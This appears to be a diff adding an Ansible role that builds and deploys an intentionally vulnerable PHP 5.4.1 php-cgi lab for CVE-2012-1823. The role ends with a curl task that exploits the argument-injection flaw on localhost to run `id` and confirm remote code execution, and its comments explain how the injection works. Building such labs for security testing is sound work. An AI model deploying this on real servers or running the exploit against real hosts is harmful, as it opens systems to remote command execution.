@@ -1,0 +1,250 @@
+---
+# Native (no-Docker) build + deploy of the intentionally vulnerable PHP {{ php_version }} CGI
+# SAPI (CVE-2012-1823: argument injection in php-cgi). Native equivalent of Vulhub's
+# php/CVE-2012-1823 container (vulhub/php:5.4.1-cgi).
+#
+# Vulhub serves a phpinfo-style app through Apache with php-cgi as the interpreter. The faithful
+# native translation keeps that shape: the distro Apache serves the app, but .php is handled by a
+# source-built php-cgi 5.4.1 via mod_actions + mod_cgid (the CGI SAPI, NOT mod_php) — because the
+# flaw lives entirely in php-cgi's cgi_main, which treats a query string lacking a literal '=' as
+# command-line arguments. Fixed in PHP 5.4.2 / 5.3.12, so the role pins < 5.4.2.
+
+# ---------------------------------------------------------------------------
+# Toolchain + the distro web server
+# ---------------------------------------------------------------------------
+- name: Install the build toolchain and Apache
+  become: true
+  ansible.builtin.apt:
+    name:
+      - build-essential
+      - wget
+      - apache2
+    state: present
+    update_cache: true
+
+# ---------------------------------------------------------------------------
+# Build the vulnerable php-cgi {{ php_version }} from source
+# ---------------------------------------------------------------------------
+# A minimal build (--disable-all) is deliberate: the exploit only needs core + ext/standard
+# (system/shell_exec) and the php://input stream wrapper, all of which are always compiled.
+# Skipping every optional extension avoids the openssl-3 / libxml2 / modern-header friction that
+# breaks a 2012-era PHP against a current toolchain, and keeps the surface exactly what the CVE
+# needs.
+- name: Check whether the vulnerable php-cgi is already built
+  ansible.builtin.stat:
+    path: "{{ php_prefix }}/bin/php-cgi"
+  register: php_cgi_binary
+
+- name: Ensure the source directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ src_dir }}"
+    state: directory
+    mode: "0755"
+  when: not php_cgi_binary.stat.exists
+
+- name: Download PHP {{ php_version }} source tarball
+  become: true
+  ansible.builtin.get_url:
+    url: "{{ php_src_base }}php-{{ php_version }}.tar.gz"
+    dest: "{{ src_dir }}/php-{{ php_version }}.tar.gz"
+    mode: "0644"
+  when: not php_cgi_binary.stat.exists
+
+- name: Unpack the PHP {{ php_version }} source
+  become: true
+  ansible.builtin.unarchive:
+    src: "{{ src_dir }}/php-{{ php_version }}.tar.gz"
+    dest: "{{ src_dir }}"
+    remote_src: true
+    creates: "{{ src_dir }}/php-{{ php_version }}/configure"
+  when: not php_cgi_binary.stat.exists
+
+- name: Configure the PHP build (CGI SAPI only, minimal extensions)
+  become: true
+  ansible.builtin.command:
+    cmd: >-
+      ./configure
+      --prefix={{ php_prefix }}
+      --enable-cgi
+      --disable-all
+      --disable-cli
+    chdir: "{{ src_dir }}/php-{{ php_version }}"
+    creates: "{{ src_dir }}/php-{{ php_version }}/config.status"
+  environment:
+    CFLAGS: "{{ php_build_cflags }}"
+    CPPFLAGS: "{{ php_build_cflags }}"
+  when: not php_cgi_binary.stat.exists
+
+- name: Compile PHP (make -j)
+  become: true
+  ansible.builtin.command:
+    cmd: make -j{{ ansible_processor_vcpus | default(2) }}
+    chdir: "{{ src_dir }}/php-{{ php_version }}"
+  environment:
+    CFLAGS: "{{ php_build_cflags }}"
+    CPPFLAGS: "{{ php_build_cflags }}"
+  when: not php_cgi_binary.stat.exists
+  changed_when: true
+
+- name: Install PHP (make install)
+  become: true
+  ansible.builtin.command:
+    cmd: make install
+    chdir: "{{ src_dir }}/php-{{ php_version }}"
+    creates: "{{ php_prefix }}/bin/php-cgi"
+  when: not php_cgi_binary.stat.exists
+
+# ---------------------------------------------------------------------------
+# Expose php-cgi to Apache as a CGI script
+# ---------------------------------------------------------------------------
+- name: Ensure the Apache cgi-bin directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ cgi_bin_dir }}"
+    state: directory
+    mode: "0755"
+
+- name: Place the vulnerable php-cgi where Apache can exec it
+  become: true
+  ansible.builtin.copy:
+    src: "{{ php_prefix }}/bin/php-cgi"
+    dest: "{{ cgi_bin_dir }}/php-cgi"
+    remote_src: true
+    mode: "0755"
+  notify: restart php-cgi-apache
+
+# ---------------------------------------------------------------------------
+# The vulnerable app + the Apache wiring
+# ---------------------------------------------------------------------------
+- name: Ensure the document root exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ docroot }}"
+    state: directory
+    mode: "0755"
+
+- name: Deploy the Vulhub index.php into the document root
+  become: true
+  ansible.builtin.copy:
+    src: index.php
+    dest: "{{ docroot }}/index.php"
+    mode: "0644"
+
+- name: Enable the Apache modules the CGI wiring needs (cgid, actions, alias)
+  become: true
+  ansible.builtin.command:
+    cmd: a2enmod cgid actions alias
+  register: a2enmod_cgi
+  changed_when: "'To activate the new configuration' in a2enmod_cgi.stdout or 'Enabling' in a2enmod_cgi.stdout"
+  notify: restart php-cgi-apache
+
+# The distro serve-cgi-bin.conf already ScriptAliases /cgi-bin/; drop it so our vhost owns the
+# alias and there is no duplicate-ScriptAlias warning.
+- name: Disable the distro serve-cgi-bin conf (our vhost defines its own ScriptAlias)
+  become: true
+  ansible.builtin.command:
+    cmd: a2disconf serve-cgi-bin
+  register: a2disconf_cgi
+  changed_when: "'Disabling' in a2disconf_cgi.stdout"
+  failed_when: false
+  notify: restart php-cgi-apache
+
+- name: Install the php-cgi-vuln Apache site
+  become: true
+  ansible.builtin.template:
+    src: php-cgi-vuln.conf.j2
+    dest: /etc/apache2/sites-available/php-cgi-vuln.conf
+    mode: "0644"
+  notify: restart php-cgi-apache
+
+- name: Enable the php-cgi-vuln site
+  become: true
+  ansible.builtin.command:
+    cmd: a2ensite php-cgi-vuln
+  register: a2ensite_vuln
+  changed_when: "'Enabling' in a2ensite_vuln.stdout"
+  notify: restart php-cgi-apache
+
+- name: Enable and start apache2
+  become: true
+  ansible.builtin.systemd:
+    name: apache2.service
+    state: started
+    enabled: true
+    daemon_reload: true
+
+# Apply the pending restart so the checks below hit the reconfigured server.
+- name: Apply pending restart before verifying
+  ansible.builtin.meta: flush_handlers
+
+# ---------------------------------------------------------------------------
+# Assert the VULNERABLE version actually deployed (version-pin rule).
+# ---------------------------------------------------------------------------
+- name: Query the built php-cgi version
+  become: true
+  ansible.builtin.command:
+    cmd: "{{ cgi_bin_dir }}/php-cgi -v"
+  register: php_cgi_version
+  changed_when: false
+  environment:
+    REDIRECT_STATUS: "1"
+
+- name: Fail if the built php-cgi is not the pinned vulnerable version
+  ansible.builtin.assert:
+    that:
+      - "'PHP ' + php_version in php_cgi_version.stdout"
+    fail_msg: >-
+      Expected php-cgi to report PHP {{ php_version }}. CVE-2012-1823 is only present below
+      5.4.2 / 5.3.12; a different version is not exploitable.
+
+# Wait for Apache to serve the app before firing the exploit.
+- name: Wait for the app to answer on :{{ listen_port }}
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}/index.php"
+    status_code: 200
+  register: app_up
+  retries: 15
+  delay: 2
+  until: app_up.status == 200
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: fire the real CVE-2012-1823 exploit at deploy time (fail loudly if not).
+# The query string carries no literal '=', so php-cgi treats it as argv (-d ...), enabling
+# allow_url_include + auto_prepend_file=php://input, which executes the POST body (`id`).
+# Mirrors the self-verification pattern in the other native roles.
+# ---------------------------------------------------------------------------
+- name: Exploit locally via the CVE-2012-1823 argument injection to run `id` (ground-truth RCE proof)
+  become: true
+  ansible.builtin.command:
+    argv:
+      - curl
+      - -s
+      - --max-time
+      - "25"
+      - -X
+      - POST
+      - "http://127.0.0.1:{{ listen_port }}/index.php?{{ php_cgi_exploit_query }}"
+      - -H
+      - "Content-Type: application/x-www-form-urlencoded"
+      - --data
+      - "{{ php_cgi_exploit_body }}"
+  register: cve_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the RCE returned command output (uid=...)
+  ansible.builtin.assert:
+    that:
+      - "'uid=' in cve_check.stdout"
+    success_msg: >-
+      Confirmed: PHP {{ php_version }} php-cgi CVE-2012-1823 RCE is live on :{{ listen_port }}
+      (query-string argument injection executed `id`).
+    fail_msg: >-
+      Expected `uid=` from the CVE-2012-1823 injection but did not get it. Suspect: php-cgi was
+      not reached via mod_actions (REDIRECT_STATUS unset), the built PHP is >= 5.4.2 (patched),
+      or Apache isn't serving on :{{ listen_port }}.
+
+- name: Show the RCE proof for the operator
+  ansible.builtin.debug:
+    var: cve_check.stdout_lines
